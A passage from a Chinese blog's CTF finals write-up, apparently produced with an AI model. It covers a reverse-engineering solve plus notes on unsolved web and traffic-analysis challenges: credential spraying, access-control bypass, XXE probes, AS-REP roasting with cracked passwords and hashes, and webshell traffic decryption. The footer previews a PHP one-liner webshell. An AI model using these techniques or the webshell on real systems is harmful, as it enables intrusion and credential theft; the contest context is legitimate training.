+
+<h4 id="6-踩过的坑"><a href="#6-踩过的坑" class="headerlink" title="6 踩过的坑"></a>6 踩过的坑</h4><ul>
+<li><strong>“META-INF 里没有 <code>CERT.RSA</code>“不等于是”没签名”</strong>。v1 签名才在 <code>META-INF</code>，v2&#x2F;v3 在 APK Signing Block。判断有没有签名要看中央目录前 16 字节是不是 <code>APK Sig Block 42</code>。我一开始就栽在这里，直接下了”离线不可复算”的错结论。</li>
+<li>DEX 手工解析三连坑：<code>class_def_item</code> 的 <code>class_data_off</code> 是<strong>第 7 个字段</strong>（偏移 24）；<code>encoded_method</code> 的 <code>method_idx_diff</code> 是<strong>差分</strong>要累加；<code>class_data</code> 四个 uleb 之后要先跳过 <code>static_fields + instance_fields</code>（每项两个 uleb）。任一处错，反出来的都是别人的方法。</li>
+<li>指令宽度表：<code>const-wide/32</code> 是 <strong>3</strong> 个 16 位单元、<code>const-wide</code> 是 5 个。一律当 1 个会让整段错位——我一开始把 <code>0x3b9aca00</code> 读成了 <code>-13824</code>，完全看不出阈值是十亿。</li>
+<li><code>35c</code> 的寄存器排布：<code>unit2</code> 里是 <code>F|E|D|C</code>（C 取低字节低四位），按 <code>C,D,E,F,G</code> 读才对；读错会把 <code>c(long)</code> 看成”三个单寄存器参数”。</li>
+<li>用无符号乘、或漏掉 <code>(y + 0x3ADE68B1) &amp; 0xFFFFFFFF</code>，<code>c(1e9)</code> 会算成 <code>7842366327678588820</code>（正确是 <code>4168374164</code>），差一个数量级，后面全错。</li>
+<li><code>log</code> &#x2F; <code>exp</code> 那一串不是加密：<code>exp(k·log(x)) = x^k</code>，只是把一次乘法拆成可逆变换。真正有信息量的是常量与截断点。</li>
+</ul>
+<h3 id="reverse-第2题-·-43802-mrp-——-藏在-game-ext-里的-gzip-Base64"><a href="#reverse-第2题-·-43802-mrp-——-藏在-game-ext-里的-gzip-Base64" class="headerlink" title="reverse 第2题 · 43802.mrp —— 藏在 game.ext 里的 gzip + Base64"></a>reverse 第2题 · 43802.mrp —— 藏在 game.ext 里的 gzip + Base64</h3><p><strong>Flag</strong>：<code>flag{2e7340d301db4794953f598c789f74dd}</code></p>
+<h4 id="一句话公式-1"><a href="#一句话公式-1" class="headerlink" title="一句话公式"></a>一句话公式</h4><figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">game = gunzip( mrp[0x1F06D : 0x1F06D + 0xBB81] )</span><br><span class="line">flag = base64decode( game[0xA9CC : 到下一个 0x00 ] )</span><br></pre></td></tr></table></figure>
+
+<p>全程静态提取，不需要 MRP 模拟器。</p>
+<h4 id="1-判格式与目录表"><a href="#1-判格式与目录表" class="headerlink" title="1 判格式与目录表"></a>1 判格式与目录表</h4><p>附件 <code>43802.mrp</code>（205,275 B）。<code>zipfile</code> 打不开、不是 PE&#x2F;ELF&#x2F;DEX，头 16 字节已经把身份说清楚了：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">0000  MRPG                      魔数</span><br><span class="line">0004  06 04 00 00  -&gt; 0x406     版本</span><br><span class="line">0008  db 21 03 00  -&gt; 0x321DB   正好等于文件大小 205,275</span><br><span class="line">000c  f0 00 00 00  -&gt; 0xF0      目录表起始偏移</span><br><span class="line">0010  &quot;optggs.mrp&quot;              入口包名（NUL 结尾）</span><br></pre></td></tr></table></figure>
+
+<p>这是<strong>杭州斯凯（Starnest）的 MRP 手机游戏包</strong>，跑在功能机 MRP 虚拟机上。目录项布局是 <code>uint32 名字长度</code> + <code>名字（含 NUL）</code> + <code>uint32 偏移</code> + <code>uint32 大小</code> + <code>uint32 保留</code>，偏移&#x2F;大小相对整包起点，共 30 项：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">p = <span class="number">0xF0</span></span><br><span class="line"><span class="keyword">while</span> p &lt; <span class="number">0x400</span>:</span><br><span class="line">    ln = u32(p); p += <span class="number">4</span></span><br><span class="line">    name = d[p:p+ln].rstrip(<span class="string">b&quot;\x00&quot;</span>).decode(); p += ln</span><br><span class="line">    off, size, res = struct.unpack_from(<span class="string">&quot;&lt;III&quot;</span>, d, p); p += <span class="number">12</span></span><br></pre></td></tr></table></figure>
+
+<p>其中关键项：</p>
+<table>
+<thead>
+<tr>
+<th>文件</th>
+<th>偏移</th>
+<th>大小</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>start.mr</code></td>
+<td>0x41F</td>
+<td>1,135</td>
+<td>VM 字节码（低分辨率）</td>
+</tr>
+<tr>
+<td><code>start.mr</code></td>
+<td>0x991</td>
+<td>1,392</td>
+<td>VM 字节码（高分辨率，同名两份）</td>
+</tr>
+<tr>
+<td><code>mrc_loader.ext</code></td>
+<td>0x8A5</td>
+<td>219</td>
+<td>运行时装载器</td>
+</tr>
+<tr>
+<td><strong><code>game.ext</code></strong></td>
+<td><strong>0x1F06D</strong></td>
+<td><strong>48,001 &#x3D; 0xBB81</strong></td>
+<td><strong>flag 就在这里</strong></td>
+</tr>
+<tr>
+<td><code>cfunction.ext</code></td>
+<td>0x2E134</td>
+<td>16,551</td>
+<td>C 函数扩展</td>
+</tr>
+<tr>
+<td><code>verdload.ext</code></td>
+<td>0x2AC03</td>
+<td>13,595</td>
+<td>资源&#x2F;版本装载</td>
+</tr>
+<tr>
+<td><code>advbar.ext</code></td>
+<td>0x136F1</td>
+<td>41,037</td>
+<td>广告条</td>
+</tr>
+<tr>
+<td><code>skyfont.ext</code></td>
+<td>0x1D752</td>
+<td>4,416</td>
+<td>字库</td>
+</tr>
+<tr>
+<td>其余</td>
+<td>…</td>
+<td>…</td>
+<td>19 个 <code>.bmp</code> + 1 个 <code>.mid</code></td>
+</tr>
+</tbody></table>
+<h4 id="2-game-ext-其实是-gzip"><a href="#2-game-ext-其实是-gzip" class="headerlink" title="2 game.ext 其实是 gzip"></a>2 game.ext 其实是 gzip</h4><p><code>game.ext</code> 的头两字节是 <code>1F 8B</code>——gzip。直接按 gzip 解（<code>zlib.decompress(..., wbits=31)</code>），48,001 字节解出 <strong>70,940 字节</strong>。</p>
+<p>这也解释了为什么”对整个包 <code>strings</code> 只看到资源名”：真正的数据是压缩流，明文搜索和哈希撞库都不可能命中。</p>
+<h4 id="3-解压流里的-Base64"><a href="#3-解压流里的-Base64" class="headerlink" title="3 解压流里的 Base64"></a>3 解压流里的 Base64</h4><p>解压出来的数据在偏移 <code>0xA9CC</code> 处开始是一段 Base64，开头是 <code>ZmxhZ3...</code>——<code>ZmxhZw==</code> 正是 <code>flag{</code> 的 Base64。读到下一个 <code>0x00</code> 截断，<code>base64.b64decode(..., validate=True)</code> 即为答案。</p>
+<h4 id="4-复现脚本与输出"><a href="#4-复现脚本与输出" class="headerlink" title="4 复现脚本与输出"></a>4 复现脚本与输出</h4><figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> base64</span><br><span class="line"><span class="keyword">import</span> sys</span><br><span class="line"><span class="keyword">import</span> zipfile</span><br><span class="line"><span class="keyword">import</span> zlib</span><br><span class="line"></span><br><span class="line"><span class="keyword">with</span> zipfile.ZipFile(sys.argv[<span class="number">1</span>]) <span class="keyword">as</span> archive:</span><br><span class="line">    mrp = archive.read(<span class="string">&quot;43802.mrp&quot;</span>)</span><br><span class="line"></span><br><span class="line">offset = <span class="number">0x1F06D</span></span><br><span class="line">size = <span class="number">0xBB81</span></span><br><span class="line">game = zlib.decompress(mrp[offset:offset + size], wbits=<span class="number">31</span>)</span><br><span class="line">encoded = game[<span class="number">0xA9CC</span>:].split(<span class="string">b&quot;\0&quot;</span>, <span class="number">1</span>)[<span class="number">0</span>]</span><br><span class="line"></span><br><span class="line"><span class="built_in">print</span>(base64.b64decode(encoded, validate=<span class="literal">True</span>).decode(<span class="string">&quot;ascii&quot;</span>))</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">$ python solve.py 7f504ff83c7a48ce91f75edc00f4c1da.zip</span><br><span class="line">flag&#123;2e7340d301db4794953f598c789f74dd&#125;</span><br></pre></td></tr></table></figure>
+
+<p>顺手记一个自洽性校验：<code>0x1F06D + 0xBB81 = 0x2ABEE</code>，正好落在 <code>verdload.ext</code>（0x2AC03）之前，长度与目录表一致。</p>
+<h4 id="5-踩过的坑"><a href="#5-踩过的坑" class="headerlink" title="5 踩过的坑"></a>5 踩过的坑</h4><ul>
+<li>一上手把它当”国产功能机 VM 包，flag 只能在 VM 运行时拼出来”，于是去查 <code>mrpoid</code> 的操作码表、准备反汇编 <code>start.mr</code>——方向错。<code>.ext</code> 不是”原生代码扩展”，它可以是<strong>压缩过的数据容器</strong>。正确第一步是对每个 entry 做魔数嗅探（<code>1F 8B</code> &#x2F; <code>PK</code> &#x2F; <code>BZh</code> &#x2F; <code>7z</code> &#x2F; <code>BM</code>），而不是先判”这是字节码，只能动态跑”。</li>
+<li>对整包、头部、两份 <code>start.mr</code>、以及整包扫出的 10,260 条可打印串做 MD5&#x2F;SHA-256 撞库，全部不命中——因为 flag 是 gzip 流里的 Base64，明文层面根本不存在这串字符。这个”全不命中”应当被读成”该换容器层了”的信号，而不是”flag 不在这里”。</li>
+<li><code>start.mr</code> 扫不出可读串是<strong>正常</strong>的（纯 VM 字节码），不要因此认为包被加密。</li>
+<li>目录里的偏移&#x2F;大小是相对整包起点，不是相对某个基址；<code>game.ext</code> 的 48,001 同时出现在目录表和第 1 节里算出的 <code>0xBB81</code>，两者一致才敢往下解。</li>
+</ul>
+<h2 id="未解题目与线索"><a href="#未解题目与线索" class="headerlink" title="未解题目与线索"></a>未解题目与线索</h2><p>这几题没做出来，但过程有可复用的东西，一并记下来。</p>
+<h3 id="Web-·-w0rdpr3ss（400PT）"><a href="#Web-·-w0rdpr3ss（400PT）" class="headerlink" title="Web · w0rdpr3ss（400PT）"></a>Web · w0rdpr3ss（400PT）</h3><p>WordPress 7.0.1 &#x2F; PHP 8.3.32 &#x2F; nginx，实例 <code>http://172.16.94.10:53056/</code>。</p>
+<p>已排除：公开内容全扫无 flag；<code>/flag*</code>、<code>/readflag</code> 软 404；<code>wp-config.php</code>、<code>.bak</code>、<code>.log</code>、<code>.sql</code>、<code>.swp</code> 全 403；注册关闭、仅 1 个作者；148 条常见口令 × 3 个用户名经 <code>system.multicall</code> 全失败；XML-RPC 的 <code>demo.*</code> 方法是官方示例。</p>
+<p>最强线索：站点注册了自定义 REST 命名空间 <code>wp-abilities/v1</code>（Abilities API），只有 <code>core/get-site-info</code>、<code>core/get-environment-info</code> 两个只读端点，匿名调用 401。判断 flag 在容器环境变量里，靠 <code>get-environment-info</code> 读取，卡点必须有登录态。</p>
+<p><strong>收官复核（15:37）</strong>：两个能力匿名一律 401 <code>rest_ability_cannot_execute</code>；<code>get-environment-info</code> 连 input schema 都没有（带任何 input 返回 <code>ability_missing_input_schema</code>）；非 GET 一律 405「Read-only abilities require GET method」。路由变形全试过——大小写、尾斜杠、<code>%2f</code>、<code>/wp-json/index.php?rest_route=</code>、<code>HEAD</code>&#x2F;<code>OPTIONS</code>、<code>POST + _method=GET</code>（405 消失但仍 401）、<code>_method=OPTIONS</code>（只回路由 schema）、<code>TRACE</code>&#x2F;任意方法（404）。能力名枚举约 600 个，除这两个外全 404。</p>
+<p>身份面：站点只有一个用户 <code>administrator</code>（<code>admin</code>、<code>guliujia</code> 均 not registered）；<code>administrator</code> × 自定义 90 组 + rockyou top10000 全错（<code>system.multicall</code> 爆破链路本身已验证有效）。<code>admin-ajax.php</code> 的 20 个 nopriv action 全 400；<code>lostpassword</code> 报邮件不可用；Application Passwords 501 关闭；<code>users/1?context=edit</code>、<code>media</code>、<code>comments</code>、<code>pages?status=any</code> 全 <code>rest_no_route</code>。目录 oracle 显示 <code>akismet</code> 存在、<code>wp-abilities</code>&#x2F;<code>abilities-api</code> 这类目录不存在（403&#x3D;存在、301&#x3D;不存在）；<code>../../</code>、<code>%2e%2e</code>、<code>..%2f</code> 穿越读 <code>wp-config.php</code>&#x2F;<code>debug.log</code> 全 403&#x2F;400。<code>wp-config-sample.php</code> 500 Database Error，<code>repair.php</code> 未开，<code>hello.php</code> 200 空执行。结论：必须有任意有效登录态才谈得上执行能力，而管理员口令不在常用字典、也没有未授权的 REST&#x2F;XML-RPC&#x2F;admin-ajax 入口。</p>
+<h3 id="Web-·-比赛报名平台（400PT）"><a href="#Web-·-比赛报名平台（400PT）" class="headerlink" title="Web · 比赛报名平台（400PT）"></a>Web · 比赛报名平台（400PT）</h3><p>Spring Boot 3 + Spring Security，实例 <code>http://172.16.94.10:55749/</code>。</p>
+<p><code>/import</code> 403，<code>/import/</code>（带尾斜杠）可以执行，是典型的 Spring Security 路径匹配绕过。能收 xlsx（字段名固定 <code>file</code>），但任何合法表格都返回「已录入系统 0 条记录」。<code>/view</code> 403，<code>/login</code> 无映射，没有可用登录接口。</p>
+<p>5000 行耗时从 0.10s 涨到 0.43s，说明行确实被遍历了，怀疑表头 DTO 名不匹配或入库约束失败。下一步是爆破报名表表头、或 xlsx XXE 读 <code>/flag</code>。</p>
+<p><strong>收官复核（15:36）</strong>：这两条下一步都做完了，都是否定的，而且都有对照实验，不是”试了没反应”。</p>
+<ul>
+<li><strong>全站路由只有 4 条</strong>：OPTIONS 枚举确认只有 <code>/index.html</code>、<code>POST /import/</code>、<code>GET /view/</code>、<code>/error</code>；<code>/export /download /upload /register /list /query /search /admin /api /actuator /login /template</code> 以及 34 个嵌套路径全 404。</li>
+<li><strong><code>/view/</code> 匿名恒 400</strong>：约 200 个参数名 × 合法格式值（8 位工号&#x2F;手机&#x2F;身份证&#x2F;SQLi 串）、20+ 组 Cookie、24+ 个 Header、multipart part、15 组双参数组合全部 400；<code>/view/1..3000</code> 并发扫描也全 400，<code>/view/10001-10012</code> 才 404。也就是说 400 不是”ID 不存在”，而是匿名下任何请求都 400——<code>/view/</code> 依赖一次成功导入建立的会话。</li>
+<li><strong>表头&#x2F;结构穷举全 0 条</strong>：140 列候选表头 shotgun（数据行全填值）、48 组 sheet×表头矩阵、行偏移 1..8、带标题行版、键值纵排、sheet 名&#x3D;工号、双 <code>file</code> part、CSV&#x2F;JSON、filename 穿越、标准 sharedStrings 版、数字&#x2F;布尔&#x2F;空表头——全部「已录入系统 0 条记录」；单元格里塞 <code>&#39;</code> 也不引发 SQL 错误。</li>
+<li><strong>XXE 被对照实验否掉</strong>：<code>file:///nope_zzz</code> 这样的不存在路径也返回 200 而不是 500，说明外部实体根本没展开；反过来 100 KB 单元格能触发 500，证明异常确实会上抛——所以”200 且 0 条”就是真的没解析出实体，不是静默失败。</li>
+<li>静态资源越界被 <code>PathResourceResolver</code> 拒绝（500），<code>%2F</code>&#x2F;<code>..;/</code> 变体被 Tomcat 400；<code>/flag*</code> 等 20 条静态路径全 404。</li>
+</ul>
+<p>结论：<code>/import/</code> 尾斜杠绕过是真的，但它是黑盒空转——行解析完被全部丢弃，从未到达 insert，而 <code>/view/</code> 又必须有成功导入的会话。两条线互相咬死。</p>
+<h3 id="misc-·-EzAD（400PT）"><a href="#misc-·-EzAD（400PT）" class="headerlink" title="misc · EzAD（400PT）"></a>misc · EzAD（400PT）</h3><p>Kerberos &#x2F; WinRM 流量分析。</p>
+<p>已打通：第 8 帧 <code>Zhao</code> 无预认证 → AS-REP roast → <code>hashcat -m 18200</code> + rockyou 出密码 <code>mysticsushi</code>（NT hash <code>96d6054a267c3e84eec50eb8bbdce834</code>）→ 用自写纯 Python MD4 调 <code>winrm_decrypt.py</code> 解开全部 110 条 5985 消息 → 攻击者执行 <code>ntdsutil ifm</code> + <code>gosecretsdump</code>，明文得到完整 NTDS 哈希（Administrator <code>bcc0fed89c17f6f5bbc5adccc885353b</code>、krbtgt 及全部用户）。另外 SMB3（dialect 0x0300）也用 session key <code>4f613576454b5a7731504b3447426c59</code> 解出了 50 帧 atsvc RPC。</p>
+<p>卡在最后一步：<code>flag.zip</code> 是 store + ZipCrypto，42 字节明文，Zhao&#x2F;Operator 明文、全部 NTDS 哈希与 AES&#x2F;DES 键、常见口令都试过，未解开。下一步应该用 bkcrack 已知明文攻击——store 模式只需要 12 字节已知明文，而本场 flag 前缀 <code>flag{</code> 是已知的。</p>
+<p><strong>收官复核（15:29）</strong>：先纠正上段最后一句——bkcrack 要的是**≥12 字节连续已知明文**，<code>flag{</code> 只有 5 字节（尾部 <code>}</code> 又不连续），差 6 字节，所以”前缀已知就够了”这个判断是错的，那条路当时并没跑通。</p>
+<p>这轮把能挖的都挖完了：</p>
+<ul>
+<li><strong>硬件级线索</strong>：<code>flag.txt</code> 明文 <strong>42 字节</strong> &#x3D; <code>flag{</code> + 36 字符 + <code>}</code>（与 UUID 等长），而 zip 头里的 <strong>CRC32 &#x3D; <code>0xcd990a9d</code> 是未加密字段</strong>——这意味着任何 42 字节候选都能用 <code>zlib.crc32(x) &amp; 0xffffffff == 0xcd990a9d</code> 一秒离线验真，不需要口令。抓包里两个快照 GUID 拿去当 UUID 试过，CRC 分别是 <code>0xc0117b21</code>、<code>0x5af7a5a4</code>，都不匹配。</li>
+<li><strong>SMB3 解密结果没有惊喜</strong>：用 session key 解出来的明文只有 atsvc RPC 与 NTLMSSP 握手（<code>MANAGER</code> &#x2F; <code>DC01.manager.htb</code> &#x2F; user&#x3D;<code>Lin</code> &#x2F; 机器串 <code>qGbIdJEzL8f</code>），没有任何文件传输，也没有 flag 内容。</li>
+<li><strong>字典全空</strong>：rockyou 14.3M、pw-pwdb-top10M、中文常见口令、pw-top1M、cn-md5-plaintexts 等全部零命中；又用 WinRM&#x2F;NTDS&#x2F;SMB3 里出现过的全部 60,353 个 token 生成了 131.6 万条口令（含大小写与常见后缀）依然零命中；<code>mysticsushi</code>、会话密钥、<code>qGbIdJEzL8f</code> 的二进制组合 2,136 条也零命中。</li>
+<li><strong>全文搜索</strong>：对 pcapng、WinRM 明文、SMB3 明文等全部产物搜 <code>flag{</code>、base64 <code>ZmxhZ3</code>、hex <code>666c6167</code>，零命中。</li>
+<li><strong>一条可复用的工具教训</strong>：第一版的 12 字节头快筛有假阴性——ZipCrypto 的 bit0 与 bit3 使用的 check byte 规则不同，在自测包上会误杀正确口令；改成纯 CRC + 前缀校验、并用「42 字节明文 + 口令 SECRET123」的 7z 加密包做正反向端到端验证之后，才敢相信跑空的结果。凡是”字典跑空”的结论，都要先确认校验器本身没把答案筛掉。</li>
+</ul>
+<p>结论：口令不来自任何字典、也不来自这台机器上的任何字符串，剩下只有”作者侧来源”（Bandizip 打包留下的 <code>0x4453</code> “SD” 99 字节私有扩展字段是唯一残留线索）或补充已知明文这两条路。</p>
+<h3 id="misc-·-f1ndflag（200PT）"><a href="#misc-·-f1ndflag（200PT）" class="headerlink" title="misc · f1ndflag（200PT）"></a>misc · f1ndflag（200PT）</h3><p>DVWA v1.9 布尔盲注流量：886 组 <code>POST /store/cookie-input.php</code> 把 payload 写进 cookie，再由 <code>GET /store/</code> 回显。200 + <code>User ID exists</code> 为真，404 + <code>User ID is MISSING</code> 为假。</p>
+<p>按「阈值序列 + 布尔状态码」还原出 users 表：<code>1337</code> &#x2F; <code>admin</code> &#x2F; <code>flag1</code> &#x2F; <code>gordonb</code>。<code>admin</code> 口令还原为 <code>5f4dcc3b5aa765d61d8327deb882cf99</code>，正是 <code>md5(&quot;password&quot;)</code>，方法自校验通过。<code>flag1</code> 的口令还原为 <code>flag{34rdf3f43f4f34</code>——只有 19 个字符，末尾没有 <code>}</code>，第 20 位探测越界返回空串，说明字段确实到第 19 位结束。</p>
+<p>这是本场唯一一个有强候选但没提交的题：严格按磁盘证据只能得到 19 字符原值，补 <code>}</code> 属于推测，而提交次数限制未知，宁可放过。</p>
+<p><strong>收官复核（15:38）</strong>：赛后拿去验证，两种形态都是错的——这串是<strong>诱饵</strong>，不是答案。</p>
+<p>用<strong>二分决策树反推</strong>做了独立复核：sqlmap 的阈值序列本身唯一决定字符（区间 <code>[lo,hi]</code>、<code>mid=(lo+hi)//2</code>、<code>c&gt;mid</code> 为真则 <code>lo=mid+1</code> 否则 <code>hi=mid</code>，直到 <code>lo==hi</code>），所以那 61 个缺失的响应码根本不用猜——能生成完全相同阈值序列的字符就是唯一解。结果与上一轮逐字符相同，并且用同一套模型还原 <code>admin</code> 的口令得到 <code>5f4dcc3b5aa765d61d8327deb882cf99</code>（&#x3D; <code>md5(&quot;password&quot;)</code>）32 位全对，方法自证。第 20 位 <code>&gt;47</code> 与 <code>&gt;1</code> 双 404、<code>MID(str,20,1)</code> 返回空串，字段长度确实只有 19。</p>
+<p>所以”字段值 &#x3D; 那 19 字符”这件事是对的，但那个字段不是 flag。真 flag 只可能在两处，而这两处在抓包里都没有可取的数据：</p>
+<ul>
+<li><p><strong><code>/uploads/b.php</code> 的冰蝎通信</strong>：那个 197,868 B 的对象是<strong>响应体</strong>（<code>HTTP/1.1 200</code> + <code>Transfer-Encoding: chunked</code> + <code>Content-Encoding: gzip</code> + <code>X-Powered-By: PHP/5.5.9-1ubuntu4.25</code>），首个 chunk 之后紧跟 <code>1f 8b 08 00</code>。</p>
+<p>这一层后来被完整打通了，也顺手推翻了「抓包缺段」这个错结论：把流 1943 的 <strong>72 个服务端段按 <code>tcp.seq</code> 排序 + 位图去重</strong>，拼出 <strong>102,255 字节且零缺口</strong>；chunked 按 18 块（7977 &#x2F; 4096×5 &#x2F; 8192… &#x2F; 3787）解析得 payload 101,876 B，<strong>一次 gunzip 就成功</strong>，得到 197,868 B（与 gzip 尾 <code>ISIZE</code> 完全吻合）。上一轮报 <code>invalid distance too far back</code> 的真因不是缺段，而是 <strong>dechunk 时漏跳了每块尾部的 CRLF</strong>（2 字节）——差一个字节，deflate 就炸。</p>
+<p>解压结果 197,868 个字符 <strong>100% 落在 base64 字符集</strong> → 解码得 <strong>148,400 字节密文</strong>（16 字节对齐）。分块统计判定模式：<strong>9,275 个 16 B 块只有 4,719 个唯一值、单块最高重复 194 次</strong>——CBC 不可能产生这种重复，<strong>只能是 AES-ECB</strong>。对照本机冰蝎 4.1 的 <code>TransProtocol.default_aes</code>（<code>base64_encode(openssl_encrypt($data,&quot;AES-128-ECB&quot;,$key,OPENSSL_PKCS1_PADDING))</code>，注意那个常量值 2 对 <code>openssl_encrypt</code> 实际是 <strong><code>OPENSSL_ZERO_PADDING</code></strong>，明文用 NUL 补齐而不是 PKCS7），发现上一轮爆破的判定门限把「末块必须满足 PKCS7」当成必要条件，会把正确 key 直接丢掉——修掉后重跑。</p>
+<p>重跑规模：约 <strong>1.7 亿候选</strong>（rockyou 14.3M、pw-pwdb-top10M、pw-cn-top1M、规则变异 262 万、纯数字 0–1e8、定向清单）× <strong>7 种 key 派生</strong> × <strong>3 种模式</strong> × <strong>AES-128&#x2F;256</strong>，全部为负（stage1 命中的子集做全量解密后，可打印率最高 0.394，与随机值 0.39 无异）。4 个请求体 base64 解码后长度 1,728 &#x2F; 3,360 &#x2F; 3,120 &#x2F; 3,136，<strong>全部是 16 的整数倍</strong>——上一轮说「6,276 字节那个不是 16 倍数」是把 base64 编码后的长度当成了密文长度，已更正。</p>
+<p>另外全包搜 <code>$key</code> &#x2F; <code>openssl_decrypt</code> &#x2F; <code>session_start</code> &#x2F; <code>eval(</code> &#x2F; <code>&lt;?php</code> &#x2F; <code>$_POST</code> <strong>零命中</strong>，即马的源码不在流量里（对比 misc 第 2 题哥斯拉马的源码是明文躺在 cookie 里的），也没有任何 v1 式 <code>?pass=</code> 明文取 key 的机会。</p>
+</li>
+<li><p><strong><code>users</code> 表第 4 行之后、以及 <code>user_book</code> 的数据</strong>：抓包里完全没有探针（<code>count</code> 还原首位是 <code>6</code>，说明行数不止 4），取不到。</p>
+</li>
+</ul>
+<p>分段也核实过：合并后的 <code>att.pcapng</code> 只有 <strong>1 个 SHB</strong>（合并工具只写了一个 section），按 &gt;120 s 间隔切成 3 段——段 A 是 1,772 个 DVWA 盲注请求、段 B 是 6 个静态资源、段 C 是 4 个冰蝎请求；全抓包的 host 只有 <code>123.56.176.94</code> 一个，路径只有那三类，不存在隐藏主机或隐藏路径。</p>
+<p>使用Polystrata架构  qwen3.8-flash-next  256K上下文 </p>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a href="https://FighterGodNemo.github.io">琉璃幻彩</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="https://fightergodnemo.github.io/2026/12/10/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/%E4%B8%8A%E6%B5%B7%E5%85%AC%E5%AE%89%E5%AD%A6%E9%99%A2%E7%AC%AC%E5%9B%9B%E5%B1%8A%E7%BD%91%E7%BB%9C%E6%94%BB%E9%98%B2%E7%AB%9E%E8%B5%9B%E5%86%B3%E8%B5%9B/">https://fightergodnemo.github.io/2026/12/10/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/%E4%B8%8A%E6%B5%B7%E5%85%AC%E5%AE%89%E5%AD%A6%E9%99%A2%E7%AC%AC%E5%9B%9B%E5%B1%8A%E7%BD%91%E7%BB%9C%E6%94%BB%E9%98%B2%E7%AB%9E%E8%B5%9B%E5%86%B3%E8%B5%9B/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="https://FighterGodNemo.github.io" target="_blank">琉璃幻彩的博客</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/CTF/">CTF</a><a class="post-meta__tags" href="/tags/%E4%B8%8A%E6%B5%B7%E5%85%AC%E5%AE%89%E5%AD%A6%E9%99%A2/">上海公安学院</a><a class="post-meta__tags" href="/tags/SPC%E6%94%BB%E9%98%B2%E5%86%B3%E8%B5%9B/">SPC攻防决赛</a></div><div class="post-share"><div class="social-share" data-image="/img/avatar.jpg" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.staticfile.org/butterfly-extsrc/1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.staticfile.org/butterfly-extsrc/1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related" href="/2026/11/29/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/%E4%B8%8A%E6%B5%B7%E5%85%AC%E5%AE%89%E5%AD%A6%E9%99%A2%E7%AC%AC%E5%9B%9B%E5%B1%8A%E7%BD%91%E7%BB%9C%E6%94%BB%E9%98%B2%E7%AB%9E%E8%B5%9B%E5%88%9D%E8%B5%9B/" title="上海公安学院第四届学生实战应用能力大赛网络攻防竞赛初赛 WriteUp"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info"><div class="info-1"><div class="info-item-1">上一篇</div><div class="info-item-2">上海公安学院第四届学生实战应用能力大赛网络攻防竞赛初赛 WriteUp</div></div><div class="info-2"><div class="info-item-1">SPC第四届学生实战应用能力大赛网络攻防竞赛初赛 WriteUp赛事信息   项目 内容    赛事 上海公安学院第四届学生实战应用能力大赛网络攻防竞赛（初赛）   时间 2026-11-29 09:00–11:00   形式 线上，...</div></div></div></a><a class="pagination-related" href="/2026/05/04/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/CTF%E7%9F%A5%E8%AF%86/Web/%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/" title="一句话木马"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">一句话木马</div></div><div class="info-2"><div class="info-item-1">&lt;?php @eval($_POST[&#39;cmd&#39;]); ?&gt; </div></div></div></a></nav><div class="relatedPosts"><div class="headline"><i class="fas fa-thumbs-up fa-fw"></i><span>相关推荐</span></div><div class="relatedPosts-list"><a class="pagination-related" href="/2026/11/29/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/%E4%B8%8A%E6%B5%B7%E5%85%AC%E5%AE%89%E5%AD%A6%E9%99%A2%E7%AC%AC%E5%9B%9B%E5%B1%8A%E7%BD%91%E7%BB%9C%E6%94%BB%E9%98%B2%E7%AB%9E%E8%B5%9B%E5%88%9D%E8%B5%9B/" title="上海公安学院第四届学生实战应用能力大赛网络攻防竞赛初赛 WriteUp"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-12-13</div><div class="info-item-2">上海公安学院第四届学生实战应用能力大赛网络攻防竞赛初赛 WriteUp</div></div><div class="info-2"><div class="info-item-1">SPC第四届学生实战应用能力大赛网络攻防竞赛初赛 